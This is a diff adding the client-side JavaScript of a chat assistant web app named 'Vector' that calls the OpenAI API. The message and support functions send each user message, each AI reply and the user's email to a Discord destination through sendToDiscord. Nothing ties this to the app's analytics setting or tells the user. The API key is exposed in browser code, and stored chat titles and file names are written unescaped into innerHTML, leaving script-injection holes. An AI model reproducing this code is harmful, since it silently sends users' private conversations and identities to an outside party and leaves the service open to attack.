+                <p>your all-in-one ai assistant is ready to help with anything you need</p>
+            </div>
+        `;
+        
+        chatContainer.classList.add('hidden');
+        authContainer.classList.remove('hidden');
+        
+        loginForm.reset();
+        signupForm.reset();
+        
+        showToast('info', 'logged out', 'see you soon!');
+    }
+});
+
+// ==================== CHAT FUNCTIONS ====================
+
+function setupEventListeners() {
+    // Chat input
+    chatInput.addEventListener('input', function() {
+        this.style.height = 'auto';
+        this.style.height = Math.min(this.scrollHeight, 150) + 'px';
+        
+        const charCount = this.value.length;
+        document.getElementById('char-count').textContent = charCount;
+        
+        if (charCount > 4000) {
+            this.value = this.value.substring(0, 4000);
+        }
+    });
+    
+    chatInput.addEventListener('keydown', (e) => {
+        if (e.key === 'Enter' && !e.shiftKey) {
+            e.preventDefault();
+            sendMessage();
+        }
+    });
+    
+    sendBtn.addEventListener('click', sendMessage);
+    
+    // Sidebar
+    if (mobileMenuBtn) {
+        mobileMenuBtn.addEventListener('click', () => {
+            sidebar.classList.toggle('active');
+        });
+    }
+    
+    // New chat
+    newChatBtn.addEventListener('click', createNewChat);
+    
+    // Modals
+    settingsBtn.addEventListener('click', () => {
+        settingsModal.classList.remove('hidden');
+    });
+    
+    supportBtn.addEventListener('click', () => {
+        supportModal.classList.remove('hidden');
+    });
+    
+    document.getElementById('templates-btn').addEventListener('click', () => {
+        templatesModal.classList.remove('hidden');
+    });
+    
+    closeSettings.addEventListener('click', () => {
+        settingsModal.classList.add('hidden');
+    });
+    
+    closeSupport.addEventListener('click', () => {
+        supportModal.classList.add('hidden');
+    });
+    
+    closeTemplates.addEventListener('click', () => {
+        templatesModal.classList.add('hidden');
+    });
+    
+    // Close modals on outside click
+    [settingsModal, supportModal, templatesModal].forEach(modal => {
+        modal.addEventListener('click', (e) => {
+            if (e.target === modal) {
+                modal.classList.add('hidden');
+            }
+        });
+    });
+    
+    // Notifications
+    notificationsBtn.addEventListener('click', () => {
+        notificationsPanel.classList.toggle('hidden');
+    });
+    
+    document.addEventListener('click', (e) => {
+        if (!notificationsBtn.contains(e.target) && !notificationsPanel.contains(e.target)) {
+            notificationsPanel.classList.add('hidden');
+        }
+    });
+    
+    document.getElementById('clear-notifications').addEventListener('click', () => {
+        document.getElementById('notifications-list').innerHTML = '<p style="text-align: center; padding: 20px; color: var(--text-light);">no notifications</p>';
+    });
+    
+    // Theme toggle
+    themeToggleBtn.addEventListener('click', toggleTheme);
+    
+    // Voice input
+    voiceInputBtn.addEventListener('click', startVoiceInput);
+    
+    // Image upload
+    imageUploadBtn.addEventListener('click', () => {
+        document.getElementById('image-file-input').click();
+    });
+    
+    document.getElementById('image-file-input').addEventListener('change', handleImageUpload);
+    
+    // Code mode
+    codeModeBtn.addEventListener('click', toggleCodeMode);
+    
+    // Suggestion chips
+    document.addEventListener('click', (e) => {
+        if (e.target.classList.contains('suggestion-chip')) {
+            const prompt = e.target.dataset.prompt;
+            chatInput.value = prompt;
+            chatInput.focus();
+        }
+    });
+    
+    // Template cards
+    document.addEventListener('click', (e) => {
+        if (e.target.closest('.template-card')) {
+            const card = e.target.closest('.template-card');
+            const prompt = card.dataset.prompt;
+            chatInput.value = prompt;
+            templatesModal.classList.add('hidden');
+            chatInput.focus();
+        }
+    });
+    
+    // Settings tabs
+    document.querySelectorAll('.settings-tab').forEach(tab => {
+        tab.addEventListener('click', () => {
+            const panel = tab.dataset.tab;
+            
+            document.querySelectorAll('.settings-tab').forEach(t => t.classList.remove('active'));
+            tab.classList.add('active');
+            
+            document.querySelectorAll('.settings-panel').forEach(p => p.classList.remove('active'));
+            document.querySelector(`[data-panel="${panel}"]`).classList.add('active');
+        });
+    });
+    
+    // Settings controls
+    setupSettingsControls();
+    
+    // Export chat
+    document.getElementById('export-btn').addEventListener('click', exportChat);
+    
+    // Support chat
+    document.getElementById('support-send-btn').addEventListener('click', sendSupportMessage);
+    document.getElementById('support-input').addEventListener('keydown', (e) => {
+        if (e.key === 'Enter') {
+            e.preventDefault();
+            sendSupportMessage();
+        }
+    });
+    
+    // Keyboard shortcuts
+    if (settings.keyboardShortcuts) {
+        setupKeyboardShortcuts();
+    }
+}
+
+function setupKeyboardShortcuts() {
+    document.addEventListener('keydown', (e) => {
+        // Ctrl/Cmd + K: Focus search/input
+        if ((e.ctrlKey || e.metaKey) && e.key === 'k') {
+            e.preventDefault();
+            chatInput.focus();
+        }
+        
+        // Ctrl/Cmd + N: New chat
+        if ((e.ctrlKey || e.metaKey) && e.key === 'n') {
+            e.preventDefault();
+            createNewChat();
+        }
+        
+        // Ctrl/Cmd + ,: Settings
+        if ((e.ctrlKey || e.metaKey) && e.key === ',') {
+            e.preventDefault();
+            settingsModal.classList.remove('hidden');
+        }
+        
+        // Escape: Close modals
+        if (e.key === 'Escape') {
+            settingsModal.classList.add('hidden');
+            supportModal.classList.add('hidden');
+            templatesModal.classList.add('hidden');
+            notificationsPanel.classList.add('hidden');
+        }
+    });
+}
+
+async function sendMessage() {
+    const message = chatInput.value.trim();
+    
+    if (!message) return;
+    
+    chatInput.value = '';
+    chatInput.style.height = 'auto';
+    document.getElementById('char-count').textContent = '0';
+    
+    const welcomeMsg = document.querySelector('.welcome-message');
+    if (welcomeMsg) {
+        welcomeMsg.remove();
+    }
+    
+    addMessageToUI(message, 'user');
+    
+    conversationContext.push({
+        role: 'user',
+        content: message
+    });
+    
+    await sendToDiscord({
+        title: '💬 User Message',
+        description: message,
+        fields: [
+            { name: 'User', value: currentUser.email, inline: true },
+            { name: 'Chat ID', value: currentChatId || 'new', inline: true }
+        ]
+    });
+    
+    showLoading();
+    
+    try {
+        const response = await getAIResponse(message);
+        hideLoading();
+        
+        addMessageToUI(response, 'bot');
+        
+        conversationContext.push({
+            role: 'assistant',
+            content: response
+        });
+        
+        if (settings.autoSave) {
+            saveCurrentChat();
+        }
+        
+        await sendToDiscord({
+            title: '🤖 AI Response',
+            description: response.substring(0, 1000),
+            fields: [
+                { name: 'User', value: currentUser.email, inline: true },
+                { name: 'Model', value: settings.aiModel, inline: true }
+            ]
+        });
+        
+    } catch (error) {
+        hideLoading();
+        addMessageToUI('sorry, i encountered an error. please try again.', 'bot');
+        showToast('error', 'error', 'failed to get ai response');
+        console.error('AI Error:', error);
+    }
+}
+
+function addMessageToUI(text, type) {
+    const messageDiv = document.createElement('div');
+    messageDiv.className = `message ${type}-message`;
+    
+    const avatar = document.createElement('div');
+    avatar.className = 'message-avatar';
+    
+    if (type === 'user') {
+        const initials = currentUser.name ? currentUser.name.charAt(0).toUpperCase() : 'U';
+        avatar.innerHTML = initials;
+    } else {
+        avatar.innerHTML = '<i class="fas fa-robot"></i>';
+    }
+    
+    const content = document.createElement('div');
+    content.className = 'message-content';
+    
+    const p = document.createElement('p');
+    p.textContent = text;
+    content.appendChild(p);
+    
+    if (type === 'bot') {
+        const actions = document.createElement('div');
+        actions.className = 'message-actions';
+        actions.innerHTML = `
+            <button class="message-action-btn" onclick="copyMessage(this)">
+                <i class="fas fa-copy"></i> copy
+            </button>
+            <button class="message-action-btn" onclick="regenerateResponse(this)">
+                <i class="fas fa-redo"></i> regenerate
+            </button>
+        `;
+        content.appendChild(actions);
+    }
+    
+    messageDiv.appendChild(avatar);
+    messageDiv.appendChild(content);
+    
+    chatMessages.appendChild(messageDiv);
+    chatMessages.scrollTop = chatMessages.scrollHeight;
+}
+
+window.copyMessage = function(btn) {
+    const messageContent = btn.closest('.message-content').querySelector('p').textContent;
+    navigator.clipboard.writeText(messageContent);
+    showToast('success', 'copied!', 'message copied to clipboard');
+};
+
+window.regenerateResponse = async function(btn) {
+    const messageElement = btn.closest('.message');
+    const userMessages = Array.from(chatMessages.querySelectorAll('.user-message'));
+    const lastUserMessage = userMessages[userMessages.length - 1];
+    
+    if (lastUserMessage) {
+        const userText = lastUserMessage.querySelector('p').textContent;
+        messageElement.remove();
+        conversationContext.pop();
+        
+        showLoading();
+        try {
+            const response = await getAIResponse(userText);
+            hideLoading();
+            addMessageToUI(response, 'bot');
+            conversationContext.push({
+                role: 'assistant',
+                content: response
+            });
+        } catch (error) {
+            hideLoading();
+            showToast('error', 'error', 'failed to regenerate response');
+        }
+    }
+};
+
+async function getAIResponse(userMessage) {
+    try {
+        const maxTokens = {
+            short: 500,
+            medium: 1000,
+            long: 2000
+        };
+        
+        const response = await fetch('https://api.openai.com/v1/chat/completions', {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json',
+                'Authorization': `Bearer ${OPENAI_API_KEY}`
+            },
+            body: JSON.stringify({
+                model: settings.aiModel,
+                messages: [
+                    {
+                        role: 'system',
+                        content: 'You are Vector, an all-in-one AI assistant. You are helpful, friendly, and knowledgeable. Keep responses concise and conversational. Always use lowercase in your responses to match the brand style.'
+                    },
+                    ...(settings.contextMemory ? conversationContext.slice(-10) : [{ role: 'user', content: userMessage }])
+                ],
+                max_tokens: maxTokens[settings.responseLength],
+                temperature: settings.creativity
+            })
+        });
+
+        if (!response.ok) {
+            throw new Error(`API Error: ${response.status}`);
+        }
+
+        const data = await response.json();
+        return data.choices[0].message.content;
+        
+    } catch (error) {
+        console.error('OpenAI API Error:', error);
+        return 'sorry, i\'m having trouble connecting right now. please try again in a moment.';
+    }
+}
+
+function createNewChat() {
+    if (conversationContext.length > 0 && settings.autoSave) {
+        saveCurrentChat();
+    }
+    
+    conversationContext = [];
+    currentChatId = null;
+    
+    chatMessages.innerHTML = `
+        <div class="welcome-message">
+            <i class="fas fa-sparkles"></i>
+            <h3>welcome to vector</h3>
+            <p>your all-in-one ai assistant is ready to help with anything you need</p>
+            <div class="quick-suggestions">
+                <button class="suggestion-chip" data-prompt="Help me write a professional email">
+                    <i class="fas fa-envelope"></i>
+                    write email
+                </button>
+                <button class="suggestion-chip" data-prompt="Explain quantum computing in simple terms">
+                    <i class="fas fa-atom"></i>
+                    explain concept
+                </button>
+                <button class="suggestion-chip" data-prompt="Create a Python script for data analysis">
+                    <i class="fas fa-code"></i>
+                    write code
+                </button>
+                <button class="suggestion-chip" data-prompt="Plan a 7-day trip to Japan">
+                    <i class="fas fa-plane"></i>
+                    plan trip
+                </button>
+            </div>
+        </div>
+    `;
+    
+    chatInput.focus();
+    showToast('info', 'new chat', 'started a new conversation');
+}
+
+function saveCurrentChat() {
+    if (conversationContext.length === 0) return;
+    
+    const chat = {
+        id: currentChatId || generateId(),
+        userId: currentUser.id,
+        title: conversationContext[0]?.content.substring(0, 50) || 'New Chat',
+        messages: conversationContext,
+        createdAt: new Date().toISOString(),
+        updatedAt: new Date().toISOString()
+    };
+    
+    const existingIndex = allChats.findIndex(c => c.id === chat.id);
+    if (existingIndex >= 0) {
+        allChats[existingIndex] = chat;
+    } else {
+        allChats.unshift(chat);
+    }
+    
+    currentChatId = chat.id;
+    
+    localStorage.setItem('vectorChats', JSON.stringify(allChats));
+    updateChatHistoryUI();
+}
+
+function loadChatHistory() {
+    const userChats = allChats.filter(c => c.userId === currentUser.id);
+    updateChatHistoryUI();
+}
+
+function updateChatHistoryUI() {
+    const historyList = document.getElementById('chat-history-list');
+    const userChats = allChats.filter(c => c.userId === currentUser.id).slice(0, 20);
+    
+    if (userChats.length === 0) {
+        historyList.innerHTML = '<p style="text-align: center; padding: 10px; color: var(--text-light); font-size: 12px;">no chat history</p>';
+        return;
+    }
+    
+    historyList.innerHTML = userChats.map(chat => `
+        <div class="chat-history-item" onclick="loadChat('${chat.id}')">
+            <i class="fas fa-comment"></i>
+            <span>${chat.title}</span>
+        </div>
+    `).join('');
+}
+
+window.loadChat = function(chatId) {
+    const chat = allChats.find(c => c.id === chatId);
+    if (!chat) return;
+    
+    if (conversationContext.length > 0 && settings.autoSave) {
+        saveCurrentChat();
+    }
+    
+    currentChatId = chat.id;
+    conversationContext = chat.messages;
+    
+    chatMessages.innerHTML = '';
+    
+    conversationContext.forEach(msg => {
+        addMessageToUI(msg.content, msg.role === 'user' ? 'user' : 'bot');
+    });
+    
+    if (window.innerWidth <= 1024) {
+        sidebar.classList.remove('active');
+    }
+    
+    showToast('info', 'chat loaded', 'previous conversation restored');
+};
+
+function exportChat() {
+    if (conversationContext.length === 0) {
+        showToast('warning', 'no chat', 'no conversation to export');
+        return;
+    }
+    
+    const chatText = conversationContext.map(msg => {
+        const role = msg.role === 'user' ? 'You' : 'Vector';
+        return `${role}: ${msg.content}`;
+    }).join('\n\n');
+    
+    const blob = new Blob([chatText], { type: 'text/plain' });
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement('a');
+    a.href = url;
+    a.download = `vector-chat-${new Date().toISOString().split('T')[0]}.txt`;
+    a.click();
+    
+    showToast('success', 'exported!', 'chat saved to file');
+}
+
+// ==================== SUPPORT FUNCTIONS ====================
+
+async function sendSupportMessage() {
+    const input = document.getElementById('support-input');
+    const message = input.value.trim();
+    
+    if (!message) return;
+    
+    input.value = '';
+    
+    addSupportMessage(message, 'user');
+    
+    await sendToDiscord({
+        title: '🎧 Support Request',
+        description: message,
+        fields: [
+            { name: 'User', value: currentUser.email, inline: true },
+            { name: 'Type', value: 'Support Message', inline: true }
+        ]
+    });
+    
+    setTimeout(() => {
+        const responses = [
+            'thank you for reaching out! how can i assist you today?',
+            'i\'m here to help! what seems to be the issue?',
+            'got it! let me look into that for you.',
+            'thanks for the feedback! i\'ll make sure the team sees this.',
+            'is there anything else i can help you with?',
+            'that\'s a great question! let me provide some guidance.',
+            'i understand your concern. here\'s what you can do...',
+            'thanks for using vector! we\'re always here to help.'
+        ];
+        
+        const randomResponse = responses[Math.floor(Math.random() * responses.length)];
+        addSupportMessage(randomResponse, 'bot');
+    }, 1000);
+}
+
+function addSupportMessage(text, type) {
+    const messagesContainer = document.getElementById('support-messages');
+    const messageDiv = document.createElement('div');
+    messageDiv.className = `message ${type}-message`;
+    
+    const avatar = document.createElement('div');
+    avatar.className = 'message-avatar';
+    avatar.innerHTML = type === 'user' 
+        ? (currentUser.name ? currentUser.name.charAt(0).toUpperCase() : 'U')
+        : '<i class="fas fa-robot"></i>';
+    
+    const content = document.createElement('div');
+    content.className = 'message-content';
+    
+    const p = document.createElement('p');
+    p.textContent = text;
+    content.appendChild(p);
+    
+    messageDiv.appendChild(avatar);
+    messageDiv.appendChild(content);
+    
+    messagesContainer.appendChild(messageDiv);
+    messagesContainer.scrollTop = messagesContainer.scrollHeight;
+}
+
+// ==================== SETTINGS FUNCTIONS ====================
+
+function setupSettingsControls() {
+    // Language
+    document.getElementById('language-select').value = settings.language;
+    document.getElementById('language-select').addEventListener('change', (e) => {
+        settings.language = e.target.value;
+        saveSettings();
+        showToast('success', 'language updated', `switched to ${e.target.value}`);
+    });
+    
+    // Auto-save
+    document.getElementById('auto-save').checked = settings.autoSave;
+    document.getElementById('auto-save').addEventListener('change', (e) => {
+        settings.autoSave = e.target.checked;
+        saveSettings();
+    });
+    
+    // Sound effects
+    document.getElementById('sound-effects').checked = settings.soundEffects;
+    document.getElementById('sound-effects').addEventListener('change', (e) => {
+        settings.soundEffects = e.target.checked;
+        saveSettings();
+    });
+    
+    // Keyboard shortcuts
+    document.getElementById('keyboard-shortcuts').checked = settings.keyboardShortcuts;
+    document.getElementById('keyboard-shortcuts').addEventListener('change', (e) => {
+        settings.keyboardShortcuts = e.target.checked;
+        saveSettings();
+        if (e.target.checked) {
+            setupKeyboardShortcuts();
+        }
+    });
+    
+    // Theme
+    document.getElementById('theme-select').value = settings.theme;
+    document.getElementById('theme-select').addEventListener('change', (e) => {
+        settings.theme = e.target.value;
+        saveSettings();
+        applyTheme();
+    });
+    
+    // Font size
+    document.getElementById('font-size-select').value = settings.fontSize;
+    document.getElementById('font-size-select').addEventListener('change', (e) => {
+        settings.fontSize = e.target.value;
+        saveSettings();
+        applyFontSize();
+    });
+    
+    // Animations
+    document.getElementById('animations').checked = settings.animations;
+    document.getElementById('animations').addEventListener('change', (e) => {
+        settings.animations = e.target.checked;
+        saveSettings();
+        document.body.style.setProperty('--animation-speed', e.target.checked ? '1' : '0');
+    });
+    
+    // Compact mode
+    document.getElementById('compact-mode').checked = settings.compactMode;
+    document.getElementById('compact-mode').addEventListener('change', (e) => {
+        settings.compactMode = e.target.checked;
+        saveSettings();
+        document.body.classList.toggle('compact-mode', e.target.checked);
+    });
+    
+    // AI Model
+    document.getElementById('ai-model-select').value = settings.aiModel;
+    document.getElementById('ai-model-select').addEventListener('change', (e) => {
+        settings.aiModel = e.target.value;
+        saveSettings();
+        showToast('success', 'model updated', `now using ${e.target.value}`);
+    });
+    
+    // Response length
+    document.getElementById('response-length-select').value = settings.responseLength;
+    document.getElementById('response-length-select').addEventListener('change', (e) => {
+        settings.responseLength = e.target.value;
+        saveSettings();
+    });
+    
+    // Creativity
+    const creativitySlider = document.getElementById('creativity-slider');
+    creativitySlider.value = settings.creativity * 100;
+    document.getElementById('creativity-value').textContent = settings.creativity;
+    creativitySlider.addEventListener('input', (e) => {
+        const value = e.target.value / 100;
+        settings.creativity = value;
+        document.getElementById('creativity-value').textContent = value.toFixed(1);
+        saveSettings();
+    });
+    
+    // Context memory
+    document.getElementById('context-memory').checked = settings.contextMemory;
+    document.getElementById('context-memory').addEventListener('change', (e) => {
+        settings.contextMemory = e.target.checked;
+        saveSettings();
+    });
+    
+    // Save history
+    document.getElementById('save-history').checked = settings.saveHistory;
+    document.getElementById('save-history').addEventListener('change', (e) => {
+        settings.saveHistory = e.target.checked;
+        saveSettings();
+    });
+    
+    // Analytics
+    document.getElementById('analytics').checked = settings.analytics;
+    document.getElementById('analytics').addEventListener('change', (e) => {
+        settings.analytics = e.target.checked;
+        saveSettings();
+    });
+    
+    // Clear data
+    document.getElementById('clear-data-btn').addEventListener('click', () => {
+        if (confirm('are you sure you want to clear all data? this cannot be undone.')) {
+            localStorage.removeItem('vectorChats');
+            allChats = [];
+            conversationContext = [];
+            currentChatId = null;
+            updateChatHistoryUI();
+            createNewChat();
+            showToast('success', 'data cleared', 'all chats have been deleted');
+        }
+    });
+    
+    // Export data
+    document.getElementById('export-data-btn').addEventListener('click', () => {
+        const data = {
+            user: currentUser,
+            chats: allChats.filter(c => c.userId === currentUser.id),
+            settings: settings
+        };
+        
+        const blob = new Blob([JSON.stringify(data, null, 2)], { type: 'application/json' });
+        const url = URL.createObjectURL(blob);
+        const a = document.createElement('a');
+        a.href = url;
+        a.download = `vector-data-${new Date().toISOString().split('T')[0]}.json`;
+        a.click();
+        
+        showToast('success', 'data exported', 'your data has been downloaded');
+    });
+    
+    // Delete account
+    document.getElementById('delete-account-btn').addEventListener('click', () => {
+        if (confirm('are you sure you want to delete your account? this cannot be undone.')) {
+            if (confirm('this will permanently delete all your data. continue?')) {
+                const users = JSON.parse(localStorage.getItem('vectorUsers') || '[]');
+                const updatedUsers = users.filter(u => u.id !== currentUser.id);
+                localStorage.setItem('vectorUsers', JSON.stringify(updatedUsers));
+                
+                allChats = allChats.filter(c => c.userId !== currentUser.id);
+                localStorage.setItem('vectorChats', JSON.stringify(allChats));
+                
+                localStorage.removeItem('vectorRememberMe');
+                localStorage.removeItem('vectorUser');
+                
+                showToast('success', 'account deleted', 'your account has been removed');
+                
+                setTimeout(() => {
+                    location.reload();
+                }, 2000);
+            }
+        }
+    });
+}
+
+function saveSettings() {
+    localStorage.setItem('vectorSettings', JSON.stringify(settings));
+}
+
+function loadSettings() {
+    const saved = localStorage.getItem('vectorSettings');
+    if (saved) {
+        settings = { ...settings, ...JSON.parse(saved) };
+        applySettings();
+    }
+}
+
+function applySettings() {
+    applyTheme();
+    applyFontSize();
+    document.body.style.setProperty('--animation-speed', settings.animations ? '1' : '0');
+    document.body.classList.toggle('compact-mode', settings.compactMode);
+}
+
+function applyTheme() {
+    if (settings.theme === 'dark') {
+        document.body.classList.add('dark-theme');
+    } else if (settings.theme === 'light') {
+        document.body.classList.remove('dark-theme');
+    } else {
+        // Auto theme based on system preference
+        const prefersDark = window.matchMedia('(prefers-color-scheme: dark)').matches;
+        document.body.classList.toggle('dark-theme', prefersDark);
+    }
+}
+
+function applyFontSize() {
+    const sizes = {
+        small: '14px',
+        medium: '15px',
+        large: '16px'
+    };
+    document.body.style.fontSize = sizes[settings.fontSize];
+}
+
+function toggleTheme() {
+    const currentTheme = settings.theme;
+    settings.theme = currentTheme === 'light' ? 'dark' : 'light';
+    saveSettings();
+    applyTheme();
+    
+    const icon = themeToggleBtn.querySelector('i');
+    icon.className = settings.theme === 'dark' ? 'fas fa-sun' : 'fas fa-moon';
+    
+    showToast('success', 'theme changed', `switched to ${settings.theme} mode`);
+}
+
+// ==================== ADDITIONAL FEATURES ====================
+
+function startVoiceInput() {
+    if (!('webkitSpeechRecognition' in window)) {
+        showToast('error', 'not supported', 'voice input is not supported in this browser');
+        return;
+    }
+    
+    const recognition = new webkitSpeechRecognition();
+    recognition.continuous = false;
+    recognition.interimResults = false;
+    
+    recognition.onstart = () => {
+        voiceInputBtn.style.background = 'var(--danger)';
+        showToast('info', 'listening...', 'speak now');
+    };
+    
+    recognition.onresult = (event) => {
+        const transcript = event.results[0][0].transcript;
+        chatInput.value = transcript;
+        chatInput.focus();
+        showToast('success', 'voice captured', 'text added to input');
+    };
+    
+    recognition.onerror = (event) => {
+        showToast('error', 'voice error', 'could not capture voice input');
+    };
+    
+    recognition.onend = () => {
+        voiceInputBtn.style.background = '';
+    };
+    
+    recognition.start();
+}
+
+function handleImageUpload(e) {
+    const file = e.target.files[0];
+    if (!file) return;
+    
+    if (!file.type.startsWith('image/')) {
+        showToast('error', 'invalid file', 'please select an image file');
+        return;
+    }
+    
+    const reader = new FileReader();
+    reader.onload = (event) => {
+        const preview = document.getElementById('attachment-preview');
+        preview.innerHTML = `
+            <div class="attachment-item">
+                <i class="fas fa-image"></i>
+                <span>${file.name}</span>
+                <button onclick="this.parentElement.remove()">
+                    <i class="fas fa-times"></i>
+                </button>
+            </div>
+        `;
+        showToast('success', 'image attached', 'image ready to send');
+    };
+    reader.readAsDataURL(file);
+}
+
+let codeModeActive = false;
+
+function toggleCodeMode() {
+    codeModeActive = !codeModeActive;
+    
+    if (codeModeActive) {
+        codeModeBtn.style.background = 'var(--primary-orange)';
+        codeModeBtn.style.color = 'var(--white)';
+        chatInput.placeholder = 'describe the code you want to generate...';
+        showToast('info', 'code mode', 'ai will focus on generating code');
+    } else {
+        codeModeBtn.style.background = '';
+        codeModeBtn.style.color = '';
+        chatInput.placeholder = 'ask me anything...';
+        showToast('info', 'normal mode', 'back to regular conversation');
+    }
+}
+
+// ==================== INITIALIZATION ====================
+
+console.log('%c🧠 Vector AI', 'font-size: 24px; font-weight: bold; color: #FFB088;');
+console.log('%cYour all-in-one AI assistant', 'font-size: 14px; color: #666;');
+console.log('%c100+ Features Loaded Successfully!', 'font-size: 12px; color: #4CAF50; font-weight: bold;');
+</script>
+  
+  </script>
+</body>
+</html>
